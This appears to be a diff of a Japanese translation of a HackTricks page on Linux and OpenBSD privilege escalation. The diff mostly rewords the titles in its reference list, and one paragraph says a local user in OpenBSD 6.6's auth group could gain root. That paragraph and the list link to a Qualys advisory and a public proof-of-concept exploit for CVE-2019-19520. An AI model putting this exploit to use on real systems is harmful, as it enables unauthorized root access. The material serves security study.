+OpenBSD では、S/Key が設定されている場合、`/etc/skey` の所有者は `root:auth` であり、その記録へのアクセスには `auth` グループが必要です；YubiKey の記録は `/var/db/yubikey` に保存されます。<sup>[[16]](#references)[[17]](#references)</sup> S/Key または YubiKey が有効な脆弱な OpenBSD 6.6 の設定では、`auth` 権限を持つローカルユーザーが root 権限を取得できました；Qualys は前提条件とエクスプロイトの手順を解説しており、リンク先の PoC はそれを実装しています。<sup>[[18]](#references)[[19]](#references)</sup>
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [GUIセッションなしでのpkexec/pkttyagent認証（NixOS issue #18012）](https://github.com/NixOS/nixpkgs/issues/18012#issuecomment-335350903)
-- [2] [システムグループ - Debian Wiki](https://wiki.debian.org/SystemGroups)
-- [3] [sudoers(5) — sudo — Debian Manpages](https://manpages.debian.org/bookworm/sudo/sudoers.5.en.html)
-- [4] [pkexec — polkitリファレンスマニュアル](https://polkit.pages.freedesktop.org/polkit/pkexec.1.html)
-- [5] [polkit — polkitリファレンスマニュアル](https://polkit.pages.freedesktop.org/polkit/polkit.8.html)
-- [6] [shadow(5) — Linuxマニュアルページ](https://man7.org/linux/man-pages/man5/shadow.5.html)
-- [7] [Debianセキュリティマニュアル](https://www.debian.org/doc/manuals/securing-debian-manual/securing-debian-manual.en.pdf)
-- [8] [debugfs(8) — Linuxマニュアルページ](https://www.man7.org/linux/man-pages/man8/debugfs.8.html)
-- [9] [フレームバッファデバイス — Linuxカーネルドキュメント](https://docs.kernel.org/fb/framebuffer.html)
-- [10] [update-motd(5) — Ubuntu Manpages](https://manpages.ubuntu.com/manpages/resolute/man5/update-motd.5.html)
-- [11] [run-parts(8) — Debian Manpages](https://manpages.debian.org/unstable/debianutils/run-parts.8.en.html)
-- [12] [pspy — 権限のないユーザー向けLinuxプロセス監視ツール](https://github.com/DominicBreuker/pspy)
-- [13] [Docker Engineのセキュリティ](https://docs.docker.com/engine/security/)
-- [14] [root以外のユーザーとしてDockerを管理する](https://docs.docker.com/engine/install/linux-postinstall)
-- [15] [コンテナの実行 — Docker Docs](https://docs.docker.com/engine/containers/run/)
-- [16] [skey(5) — OpenBSDマニュアルページ](https://man.openbsd.org/skey.5)
-- [17] [login_yubikey(8) — OpenBSDマニュアルページ](https://man.openbsd.org/login_yubikey.8)
-- [18] [OpenBSDの認証に関する脆弱性 — Qualysセキュリティアドバイザリ](https://www.openwall.com/lists/oss-security/2019/12/04/5)
-- [19] [openbsd-authroot — ローカルexploit PoC](https://raw.githubusercontent.com/bcoles/local-exploits/master/CVE-2019-19520/openbsd-authroot)
-- [20] [w(1) — Linuxマニュアルページ](https://man7.org/linux/man-pages/man1/w.1.html)
-- [21] [Linux割り当て済みデバイス（4.x以降のバージョン）](https://docs.kernel.org/6.16/admin-guide/devices.html)
-- [22] [画像のインポートとエクスポート — GIMPドキュメント](https://docs.gimp.org/3.0/en/gimp-prefs-import-export.html)
-- [23] [beepデバイスの権限に関するガイダンス — Debian Sources](https://sources.debian.org/src/beep/1.4.9-1/PERMISSIONS.md)
-- [24] [sd-login — systemdマニュアル](https://freedesktop.org/software/systemd/man/latest/sd-login.html)
-- [25] [入力イベントコード — Linuxカーネルドキュメント](https://docs.kernel.org/5.18/input/event-codes.html)
-- [26] [evtest(1) — Debian Manpages](https://manpages.debian.org/bookworm/evtest/evtest.1.en.html)
+- [1] [GUI セッションなしでの pkexec/pkttyagent 認証（NixOS issue #18012）](https://github.com/NixOS/nixpkgs/issues/18012#issuecomment-335350903)
+- [2] [SystemGroups — Debian Wiki](https://wiki.debian.org/SystemGroups)
+- [3] [sudoers(5) — sudo — Debian マニュアルページ](https://manpages.debian.org/bookworm/sudo/sudoers.5.en.html)
+- [4] [pkexec — polkit リファレンスマニュアル](https://polkit.pages.freedesktop.org/polkit/pkexec.1.html)
+- [5] [polkit — polkit リファレンスマニュアル](https://polkit.pages.freedesktop.org/polkit/polkit.8.html)
+- [6] [shadow(5) — Linux マニュアルページ](https://man7.org/linux/man-pages/man5/shadow.5.html)
+- [7] [Debian セキュリティマニュアル](https://www.debian.org/doc/manuals/securing-debian-manual/securing-debian-manual.en.pdf)
+- [8] [debugfs(8) — Linux マニュアルページ](https://www.man7.org/linux/man-pages/man8/debugfs.8.html)
+- [9] [フレームバッファデバイス — Linux カーネルのドキュメント](https://docs.kernel.org/fb/framebuffer.html)
+- [10] [update-motd(5) — Ubuntu マニュアルページ](https://manpages.ubuntu.com/manpages/resolute/man5/update-motd.5.html)
+- [11] [run-parts(8) — Debian マニュアルページ](https://manpages.debian.org/unstable/debianutils/run-parts.8.en.html)
+- [12] [pspy — 非特権ユーザー向け Linux プロセス監視ツール](https://github.com/DominicBreuker/pspy)
+- [13] [Docker Engine security](https://docs.docker.com/engine/security/)
+- [14] [root 以外のユーザーとして Docker を管理する](https://docs.docker.com/engine/install/linux-postinstall)
+- [15] [コンテナの実行 — Docker ドキュメント](https://docs.docker.com/engine/containers/run/)
+- [16] [skey(5) — OpenBSD マニュアルページ](https://man.openbsd.org/skey.5)
+- [17] [login_yubikey(8) — OpenBSD マニュアルページ](https://man.openbsd.org/login_yubikey.8)
+- [18] [OpenBSD の認証に関する脆弱性 — Qualys セキュリティアドバイザリ](https://www.openwall.com/lists/oss-security/2019/12/04/5)
+- [19] [openbsd-authroot — ローカルエクスプロイト PoC](https://raw.githubusercontent.com/bcoles/local-exploits/master/CVE-2019-19520/openbsd-authroot)
+- [20] [w(1) — Linux マニュアルページ](https://man7.org/linux/man-pages/man1/w.1.html)
+- [21] [Linux 割り当てデバイス（4.x 以降）](https://docs.kernel.org/6.16/admin-guide/devices.html)
+- [22] [画像のインポートとエクスポート — GIMP ドキュメント](https://docs.gimp.org/3.0/en/gimp-prefs-import-export.html)
+- [23] [beep デバイスの権限に関するガイダンス — Debian Sources](https://sources.debian.org/src/beep/1.4.9-1/PERMISSIONS.md)
+- [24] [sd-login — systemd マニュアル](https://freedesktop.org/software/systemd/man/latest/sd-login.html)
+- [25] [入力イベントコード — Linux カーネルドキュメント](https://docs.kernel.org/5.18/input/event-codes.html)
+- [26] [evtest(1) — Debian マニュアルページ](https://manpages.debian.org/bookworm/evtest/evtest.1.en.html)
 {{#include ../../../banners/hacktricks-training.md}}
